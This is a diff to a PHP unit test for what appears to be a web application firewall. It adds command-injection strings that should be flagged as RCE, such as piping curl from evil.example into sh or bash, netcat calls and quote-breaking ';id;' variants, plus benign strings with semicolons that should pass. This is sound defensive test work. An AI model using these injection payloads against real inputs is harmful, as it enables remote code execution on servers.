@@ -65,6 +65,19 @@ final class FirewallRulesTest extends TestCase {
 			array( '<?php system("id"); ?>', 'rce' ),
 			array( ';wget http://evil.example/x.sh', 'rce' ),
 			array( '$(curl http://evil.example)', 'rce' ),
+			array( ';curl evil.example|sh', 'rce' ),
+			array( ';curl evil.example;', 'rce' ),
+			array( '\';curl evil.example\'', 'rce' ),
+			array( '";curl evil.example"', 'rce' ),
+			array( '|curl evil.example|bash', 'rce' ),
+			array( ';wget evil.example&&x', 'rce' ),
+			array( ';curl evil.example&', 'rce' ),
+			array( '`curl evil.example`', 'rce' ),
+			array( '$x;nc evil.example>x', 'rce' ),
+			array( '\';id;\'', 'rce' ),
+			array( '";id;"', 'rce' ),
+			array( ';id;#', 'rce' ),
+			array( 'x\';id;\'', 'rce' ),
 			array( 'O:8:"stdClass":0:{}', 'rce' ),
 			array( '${jndi:ldap://evil.example/a}', 'rce' ),
 		);
@@ -96,6 +109,11 @@ final class FirewallRulesTest extends TestCase {
 			array( 'user@example.com' ),
 			array( '12345' ),
 			array( 'Click on "Save" to continue' ),
+			array( 'Skills: Java; Python; Perl' ),
+			array( 'Tools: git; curl; wget; bash.' ),
+			array( 'name;id;email' ),
+			array( '"name";"id";"price"' ),
+			array( 'See; curl example, wget.' ),
 		);
 	}
 
